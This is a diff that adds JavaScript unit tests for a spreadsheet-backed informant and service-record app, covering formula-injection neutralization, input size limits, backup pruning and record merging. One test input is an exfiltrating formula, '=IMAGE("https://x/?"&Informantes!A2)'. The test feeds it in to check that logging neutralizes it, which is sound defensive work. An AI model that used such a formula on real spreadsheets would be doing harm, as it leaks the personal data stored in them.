@@ -272,3 +272,89 @@ test('backupsParaApagar mantém as 30 cópias mais recentes', () => {
   assert.deepEqual(apagar.sort(), ['f0', 'f1', 'f2']);
   assert.deepEqual(b.backupsParaApagar(arqs.slice(0, 5), 30), []);
 });
+
+// ---------- Fix round 1 ----------
+
+test('objetoParaLinha neutraliza fórmulas (=, +, -, @, tab, CR) e strings que começam com apóstrofo', () => {
+  const cab = ['nome_guerra', 'funcao_outra', 'nota', 'detalhe', 'tipo', 'json', 'ano'];
+  const l = b.objetoParaLinha(cab, { nomeGuerra: '=1+1', funcaoOutra: '+cmd', nota: '-x', detalhe: '@SUM(A1)',
+    tipo: '\tX', json: '\r=y', ano: -5 }, null);
+  assert.deepEqual(l, ["'=1+1", "'+cmd", "'-x", "'@SUM(A1)", "'\tX", "'\r=y", -5]);
+  assert.deepEqual(b.objetoParaLinha(['nota'], { nota: "'abc" }, null), ["''abc"]);
+  assert.deepEqual(b.objetoParaLinha(['nota'], { nota: 'SILVA' }, null), ['SILVA']);
+  assert.deepEqual(b.objetoParaLinha(['postos'], { postos: ['=Cap', 'Maj'] }, null), ["'=Cap/Maj"]);
+});
+
+test('neutralização: ida e volta pela planilha sem perda', () => {
+  const valores = ['=1+1', '+cmd', '-x', '@SUM', "'abc", 'normal', '-'];
+  const cab = ['nome_guerra'];
+  const linhas = [cab].concat(valores.map((v) => b.objetoParaLinha(cab, { nomeGuerra: v }, null)));
+  assert.deepEqual(b.linhasParaObjetos(linhas).map((o) => o.nomeGuerra), valores);
+  // Se o Sheets consumir o apóstrofo de texto forçado, a leitura continua correta.
+  assert.deepEqual(b.linhasParaObjetos([cab, ['=1+1'], ["'abc"]]).map((o) => o.nomeGuerra), ['=1+1', "'abc"]);
+});
+
+test('Log de corpo inválido com fórmula é neutralizado e truncado em 2000', () => {
+  const corpo = '=IMAGE("https://x/?"&Informantes!A2)' + 'x'.repeat(5000);
+  const p = b.interpretarPost(corpo);
+  assert.equal(p.ok, false);
+  const log = b.linhaDeLog({}, { ok: false, erros: p.erros }, AGORA, corpo);
+  assert.equal(log.json.length, 2000);
+  const linha = b.objetoParaLinha(CAB.Log, log, null);
+  assert.equal(linha[CAB.Log.indexOf('json')].charAt(0), "'");
+});
+
+test('interpretarPost recusa corpo > 100 KB, mais de 50 itens e textos longos', () => {
+  assert.match(b.interpretarPost('{"a":"' + 'x'.repeat(100001) + '"}').erros[0], /grande/);
+  const base = { tipo: 'REGISTRAR', idEnvio: 'e1', informante: { nomeGuerra: 'SILVA', whatsapp: '21999990000' } };
+  const itens = (n) => Array.from({ length: n }, () => ({ nomeGuerra: 'A', ano: 2009, postos: ['Cap'], funcoes: ['INSTRUTOR'] }));
+  assert.equal(b.interpretarPost(JSON.stringify(Object.assign({}, base, { itens: itens(50) }))).ok, true);
+  assert.match(b.interpretarPost(JSON.stringify(Object.assign({}, base, { itens: itens(51) }))).erros[0], /50 itens/);
+  const longo = JSON.parse(JSON.stringify(base));
+  longo.informante.nomeGuerra = 'x'.repeat(201);
+  const r = b.interpretarPost(JSON.stringify(longo));
+  assert.equal(r.ok, false);
+  assert.match(r.erros[0], /nomeGuerra.*200/);
+  assert.deepEqual(r.resumo, { idEnvio: 'e1', tipo: 'REGISTRAR' });
+  const texto = { tipo: 'CONTESTAR', idEnvio: 'c', informante: base.informante, passagemId: 'p1', motivo: 'OUTRO', texto: 'y'.repeat(500) };
+  assert.equal(b.interpretarPost(JSON.stringify(texto)).ok, true);
+  texto.texto += 'y';
+  assert.match(b.interpretarPost(JSON.stringify(texto)).erros[0], /texto.*500/);
+  const nc = Object.assign({}, base, { itens: [{ nomeGuerra: 'A', nomeCompleto: 'z'.repeat(500), ano: 2009, postos: [], funcoes: [] }] });
+  assert.equal(b.interpretarPost(JSON.stringify(nc)).ok, true);
+  const listaLonga = Object.assign({}, base, { tipo: 'CORROBORAR', passagemIds: Array.from({ length: 201 }, (_, i) => 'p' + i) });
+  assert.equal(b.interpretarPost(JSON.stringify(listaLonga)).ok, false);
+});
+
+test('backupsParaApagar só considera arquivos com o prefixo de backup', () => {
+  const pre = 'Backup Memória C Inf — ';
+  const arqs = Array.from({ length: 32 }, (_, i) => ({ id: 'f' + i, nome: pre + i, criado: new Date(2026, 0, i + 1) }))
+    .concat([{ id: 'alheio', nome: 'Planilha pessoal', criado: new Date(2020, 0, 1) }]);
+  assert.deepEqual(b.backupsParaApagar(arqs, 30, pre).sort(), ['f0', 'f1']);
+});
+
+test('planoMescla remapeia informado_por, corroborado_por e Informantes.chave', () => {
+  const abas = abasBase({
+    Passagens: aba('Passagens', [
+      { id: 'p1', chave: 'm_x', ano: 2009, postos: 'Cap', funcoes: 'INSTRUTOR', status: 'PENDENTE', informado_por: 'm_lima', corroborado_por: 'm_a;m_lima' },
+      { id: 'p2', chave: 'm_rocha', ano: 2010, postos: 'Cap', funcoes: 'INSTRUTOR', status: 'PENDENTE', informado_por: 'm_x', corroborado_por: 'm_lima' },
+      { id: 'p3', chave: 'm_y', ano: 2011, postos: 'Cap', funcoes: 'INSTRUTOR', status: 'PENDENTE', informado_por: 'm_z', corroborado_por: 'm_rocha;m_lima' },
+      { id: 'p4', chave: 'm_y', ano: 2012, postos: 'Cap', funcoes: 'INSTRUTOR', status: 'PENDENTE', informado_por: 'm_z', corroborado_por: 'm_a' }
+    ]),
+    Informantes: aba('Informantes', [
+      { whatsapp: '5521911112222', chave: 'm_lima', nome_guerra: 'LIMA', modo: 'PROPRIO' },
+      { whatsapp: '5521933334444', chave: 'm_y', nome_guerra: 'Y', modo: 'PROPRIO' }
+    ])
+  });
+  const plano = b.planoMescla(abas, 'm_rocha', 'm_lima', b.criarCtx(AGORA, 2026, () => 'u'));
+  const pas = (id) => plano.find((o) => o.aba === 'Passagens' && o.objeto.id === id);
+  assert.equal(pas('p1').objeto.informadoPor, 'm_rocha');
+  assert.deepEqual(pas('p1').objeto.corroboradoPor, ['m_a']); // quem informou não corrobora o mesmo registro
+  assert.deepEqual(pas('p2').objeto.corroboradoPor, []); // autocorroboração do militar mantido cai
+  assert.deepEqual(pas('p3').objeto.corroboradoPor, ['m_rocha']); // sem duplicata
+  assert.equal(pas('p4'), undefined);
+  const inf = plano.filter((o) => o.aba === 'Informantes');
+  assert.equal(inf.length, 1);
+  assert.equal(inf[0].linha, 2);
+  assert.equal(inf[0].objeto.chave, 'm_rocha');
+});
